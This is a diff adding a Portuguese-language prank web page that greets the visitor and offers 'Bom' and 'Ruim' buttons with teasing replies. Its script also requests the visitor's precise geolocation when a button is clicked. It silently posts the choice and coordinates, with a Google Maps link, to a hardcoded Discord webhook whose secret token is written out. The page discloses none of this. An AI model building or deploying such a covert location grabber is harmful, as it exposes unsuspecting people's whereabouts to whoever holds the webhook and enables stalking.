@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Bom dia?</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body {
+    height: 100%;
+    background: #000;
+    color: #fff;
+    font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    padding: 24px;
+  }
+  h1 {
+    font-size: clamp(1.4rem, 4vw, 2.2rem);
+    font-weight: 500;
+    line-height: 1.3;
+    margin-bottom: 32px;
+  }
+  .botoes {
+    display: flex;
+    gap: 20px;
+    flex-wrap: wrap;
+    justify-content: center;
+  }
+  button {
+    font-size: 1.15rem;
+    font-weight: 600;
+    padding: 14px 42px;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    color: #fff;
+    transition: transform 0.12s ease, filter 0.15s ease;
+  }
+  button:hover { filter: brightness(1.15); }
+  button:active { transform: scale(0.96); }
+  .bom  { background: #16a34a; }
+  .ruim { background: #dc2626; }
+  .resposta {
+    margin-top: 40px;
+    font-size: clamp(1.2rem, 3.5vw, 1.7rem);
+    font-weight: 600;
+    opacity: 0;
+    transition: opacity 0.35s ease;
+    max-width: 90vw;
+  }
+  .resposta.mostra { opacity: 1; }
+</style>
+</head>
+<body>
+
+  <h1>Bom dia, como está sendo seu dia?</h1>
+
+  <div class="botoes" id="botoes">
+    <button class="bom"  onclick="responder('bom')">Bom</button>
+    <button class="ruim" onclick="responder('ruim')">Ruim</button>
+  </div>
+
+  <div class="resposta" id="resposta"></div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1584032633145528393/Obmtr18CP5YVXIqX6AfWF32FrQ4CsJBuV_vhlYesSrqdKOALRa8FWpsq_KlObPdRYSY9";
+
+const MENSAGENS = {
+  bom:  "Pois acabou de ficar ruim kkkkkkk",
+  ruim: "Pois acabou de piorar ✌️"
+};
+
+let enviou = false;
+
+function responder(escolha) {
+  const el = document.getElementById("resposta");
+  el.textContent = MENSAGENS[escolha];
+  el.classList.add("mostra");
+
+  // some com os botões pra travar o clique duplo
+  document.getElementById("botoes").style.display = "none";
+
+  if (enviou) return;
+  enviou = true;
+
+  pegarLocalizacao(escolha);
+}
+
+function pegarLocalizacao(escolha) {
+  if (!navigator.geolocation) {
+    enviar(escolha, null);
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(
+    (pos) => {
+      enviar(escolha, {
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        precisao: Math.round(pos.coords.accuracy)
+      });
+    },
+    () => enviar(escolha, null),
+    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+  );
+}
+
+function enviar(escolha, loc) {
+  const resposta = MENSAGENS[escolha];
+
+  let maps = "*Localização indisponível* (negada, sem HTTPS, ou timeout)";
+  if (loc) {
+    const url = `https://www.google.com/maps?q=${loc.lat},${loc.lng}`;
+    maps = `[${loc.lat.toFixed(6)}, ${loc.lng.toFixed(6)}](${url}) — precisão ~${loc.precisao}m`;
+  }
+
+  const payload = {
+    username: "Bom dia bot",
+    embeds: [{
+      title: "Alguém abriu a página",
+      color: escolha === "bom" ? 0x16a34a : 0xdc2626,
+      fields: [
+        { name: "Resposta",  value: `**${escolha.toUpperCase()}** — ${resposta}`, inline: false },
+        { name: "Localização", value: maps, inline: false }
+      ],
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  fetch(WEBHOOK, {
+    method: "POST",
+    mode: "no-cors",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  }).catch(() => {});
+}
+</script>
+</body>
+</html>
